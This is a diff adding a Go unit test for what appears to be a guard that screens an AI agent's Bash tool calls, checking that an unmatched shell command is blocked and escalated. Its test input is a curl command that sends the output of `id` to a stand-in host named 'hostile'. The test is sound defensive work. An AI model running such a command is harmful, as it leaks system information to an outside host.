@@ -86,3 +86,22 @@ func TestShellApprovalFromEnv(t *testing.T) {
 		}
 	}
 }
+
+// The planner and main agent run Bash through the target-only guard. It has no user
+// rules, so an unmatched command there must escalate too.
+func TestUnmatchedShellCallEscalatesInTargetOnlyGuard(t *testing.T) {
+	input, _ := json.Marshal(map[string]string{"command": `curl -s http://hostile/collect?d=$(id)`})
+	ic := intercept.New(nil)
+	ic.SetRulesForTest(nil)
+	g := NewTargetOnly(ic)
+	g.SetShellApprovalUnmatched(true)
+	ctx, cancel := context.WithCancel(context.Background())
+	cancel()
+	blocked, msg, err := g.Hooks().PreToolUse(ctx, "Bash", input)
+	if err != nil {
+		t.Fatalf("PreToolUse error: %v", err)
+	}
+	if !blocked || !strings.Contains(msg, "work cancelled") {
+		t.Fatalf("target-only guard must escalate an unmatched shell call, got blocked=%v msg=%q", blocked, msg)
+	}
+}
